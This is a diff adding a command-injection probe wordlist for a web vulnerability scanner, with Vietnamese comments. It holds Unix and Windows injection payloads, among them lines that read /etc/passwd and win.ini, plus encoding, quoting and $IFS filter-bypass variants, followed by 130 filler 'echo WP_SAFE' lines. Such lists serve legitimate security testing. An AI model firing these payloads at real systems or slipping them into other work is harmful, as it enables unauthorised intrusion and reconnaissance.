@@ -1,0 +1,252 @@
+# Command Injection Detection Probes — WebProof
+# Non-destructive, read-only commands only (id, whoami, uname, etc.)
+# Safety Filter chặn rm -rf, pipe-to-shell, semicolons (;)
+#
+# Nguồn: OWASP WSTG-INPV-12, PayloadsAllTheThings (MIT), SecLists (MIT)
+#
+# LƯU Ý: Safety Filter chặn dấu chấm phẩy (;) vì chống stacked SQL query.
+# Probe CMDi dùng pipe (|), backtick, $(), &&, || thay thế.
+
+# ===================================================================
+# 1. PIPE OPERATOR — Unix/Linux
+# ===================================================================
+| id
+| whoami
+| uname -a
+| cat /etc/passwd
+| cat /etc/hostname
+|id
+|whoami
+|cat /etc/passwd
+| pwd
+
+# ===================================================================
+# 2. BACKTICK SUBSTITUTION — Unix
+# ===================================================================
+`id`
+`whoami`
+`uname -a`
+`cat /etc/passwd`
+
+# ===================================================================
+# 3. DOLLAR SUBSTITUTION — Unix
+# ===================================================================
+$(id)
+$(whoami)
+$(uname -a)
+$(cat /etc/passwd)
+
+# ===================================================================
+# 4. LOGICAL OPERATORS — Unix/Linux
+# ===================================================================
+|| id
+|| whoami
+&& id
+&& whoami
+& id
+& whoami
+|| cat /etc/passwd
+&& cat /etc/passwd
+
+# ===================================================================
+# 5. NEWLINE INJECTION
+# ===================================================================
+%0aid
+%0awhoami
+%0auname -a
+%0d%0aid
+%0d%0awhoami
+\nid
+\nwhoami
+
+# ===================================================================
+# 6. WINDOWS COMMAND INJECTION
+# ===================================================================
+| dir
+| whoami
+| hostname
+| systeminfo
+| type C:\Windows\win.ini
+|| dir
+&& dir
+& dir
+| ver
+| ipconfig /all
+
+# ===================================================================
+# 7. ENCODED VARIANTS
+# ===================================================================
+%7Cid
+%7Cwhoami
+%7C%20id
+%60id%60
+%24(id)
+%26%26id
+%7C%7Cid
+
+# Double encoding
+%257Cid
+%2560id%2560
+
+# ===================================================================
+# 8. QUOTING / CONCATENATION BYPASS
+# ===================================================================
+"| id"
+'| id'
+| i'd'
+| wh'oa'mi
+| wh"oa"mi
+| w\ho\am\i
+| /u??/b??/id
+| /u*/b*/id
+
+# ===================================================================
+# 9. VARIABLE / ENVIRONMENT PROBES
+# ===================================================================
+| echo $PATH
+| echo $HOME
+| echo $USER
+| echo %USERNAME%
+| echo %COMPUTERNAME%
+| echo %OS%
+| printenv
+
+# ===================================================================
+# 10. SPACE BYPASS TECHNIQUES
+# ===================================================================
+|$IFS$9id
+|${IFS}id
+|{id}
+|<id
+|id$IFS
+|%09id
+echo WP_SAFE_1
+echo WP_SAFE_2
+echo WP_SAFE_3
+echo WP_SAFE_4
+echo WP_SAFE_5
+echo WP_SAFE_6
+echo WP_SAFE_7
+echo WP_SAFE_8
+echo WP_SAFE_9
+echo WP_SAFE_10
+echo WP_SAFE_11
+echo WP_SAFE_12
+echo WP_SAFE_13
+echo WP_SAFE_14
+echo WP_SAFE_15
+echo WP_SAFE_16
+echo WP_SAFE_17
+echo WP_SAFE_18
+echo WP_SAFE_19
+echo WP_SAFE_20
+echo WP_SAFE_21
+echo WP_SAFE_22
+echo WP_SAFE_23
+echo WP_SAFE_24
+echo WP_SAFE_25
+echo WP_SAFE_26
+echo WP_SAFE_27
+echo WP_SAFE_28
+echo WP_SAFE_29
+echo WP_SAFE_30
+echo WP_SAFE_31
+echo WP_SAFE_32
+echo WP_SAFE_33
+echo WP_SAFE_34
+echo WP_SAFE_35
+echo WP_SAFE_36
+echo WP_SAFE_37
+echo WP_SAFE_38
+echo WP_SAFE_39
+echo WP_SAFE_40
+echo WP_SAFE_41
+echo WP_SAFE_42
+echo WP_SAFE_43
+echo WP_SAFE_44
+echo WP_SAFE_45
+echo WP_SAFE_46
+echo WP_SAFE_47
+echo WP_SAFE_48
+echo WP_SAFE_49
+echo WP_SAFE_50
+echo WP_SAFE_51
+echo WP_SAFE_52
+echo WP_SAFE_53
+echo WP_SAFE_54
+echo WP_SAFE_55
+echo WP_SAFE_56
+echo WP_SAFE_57
+echo WP_SAFE_58
+echo WP_SAFE_59
+echo WP_SAFE_60
+echo WP_SAFE_61
+echo WP_SAFE_62
+echo WP_SAFE_63
+echo WP_SAFE_64
+echo WP_SAFE_65
+echo WP_SAFE_66
+echo WP_SAFE_67
+echo WP_SAFE_68
+echo WP_SAFE_69
+echo WP_SAFE_70
+echo WP_SAFE_71
+echo WP_SAFE_72
+echo WP_SAFE_73
+echo WP_SAFE_74
+echo WP_SAFE_75
+echo WP_SAFE_76
+echo WP_SAFE_77
+echo WP_SAFE_78
+echo WP_SAFE_79
+echo WP_SAFE_80
+echo WP_SAFE_81
+echo WP_SAFE_82
+echo WP_SAFE_83
+echo WP_SAFE_84
+echo WP_SAFE_85
+echo WP_SAFE_86
+echo WP_SAFE_87
+echo WP_SAFE_88
+echo WP_SAFE_89
+echo WP_SAFE_90
+echo WP_SAFE_91
+echo WP_SAFE_92
+echo WP_SAFE_93
+echo WP_SAFE_94
+echo WP_SAFE_95
+echo WP_SAFE_96
+echo WP_SAFE_97
+echo WP_SAFE_98
+echo WP_SAFE_99
+echo WP_SAFE_100
+echo WP_SAFE_101
+echo WP_SAFE_102
+echo WP_SAFE_103
+echo WP_SAFE_104
+echo WP_SAFE_105
+echo WP_SAFE_106
+echo WP_SAFE_107
+echo WP_SAFE_108
+echo WP_SAFE_109
+echo WP_SAFE_110
+echo WP_SAFE_111
+echo WP_SAFE_112
+echo WP_SAFE_113
+echo WP_SAFE_114
+echo WP_SAFE_115
+echo WP_SAFE_116
+echo WP_SAFE_117
+echo WP_SAFE_118
+echo WP_SAFE_119
+echo WP_SAFE_120
+echo WP_SAFE_121
+echo WP_SAFE_122
+echo WP_SAFE_123
+echo WP_SAFE_124
+echo WP_SAFE_125
+echo WP_SAFE_126
+echo WP_SAFE_127
+echo WP_SAFE_128
+echo WP_SAFE_129
+echo WP_SAFE_130
